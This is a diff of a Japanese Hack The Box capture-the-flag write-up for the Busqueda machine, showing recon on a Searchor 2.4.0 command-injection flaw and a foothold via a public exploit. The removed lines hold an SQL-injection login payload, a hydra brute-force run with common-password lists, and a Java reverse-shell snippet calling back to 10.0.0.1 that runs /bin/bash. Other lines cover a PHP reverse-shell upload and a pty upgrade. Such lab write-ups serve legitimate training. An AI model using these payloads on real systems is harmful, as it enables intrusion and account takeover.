@@ -60,103 +60,33 @@ engine, queryに対してXSSできないかいろいろ試したがダメだっ�
  
 http://searcher.htb/search?engine=PyPi&query=apple"
 
+### ソフトバージョンをもとに、github等で脆弱性まとめがないか
+
 Searchor 2.4.0が動いている。
 
 このソフトの脆弱性を調べると[POC-Searchor-2.4.2 Exploit]([jonnyzar/POC-Searchor-2.4.2: eval() Exploit POC for Searchor 2.4.2 and lower (github.com)](https://github.com/jonnyzar/POC-Searchor-2.4.2)) や [nikn0laty/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection: Reverse Shell Exploit for Searchor <= 2.4.2 (2.4.0) (github.com)](https://github.com/nikn0laty/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection)が見つかった。
 
-[nikn0laty/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection: Reverse Shell Exploit for Searchor <= 2.4.2 (2.4.0) (github.com)](https://github.com/nikn0laty/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection) を使うと、リバースシェルが成立した。
-
-
-
-
-
-
-
-
-
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
-
 ## Foothold
 ### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
+
+[nikn0laty/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection: Reverse Shell Exploit for Searchor <= 2.4.2 (2.4.0) (github.com)](https://github.com/nikn0laty/Exploit-for-Searchor-2.4.0-Arbitrary-CMD-Injection) を使うと、リバースシェルが成立した。
+
+get User flag.
+```victom
+svc@busqueda:/var/www/app$ id
+id
+uid=1000(svc) gid=1000(svc) groups=1000(svc)
+
+svc@busqueda:/var/www/app$ cat ~/user.txt
 ```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
 
 ### 使いやすいシェル
 
 ```
 python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
+
+
 
 ## 管理者権限を取得
 
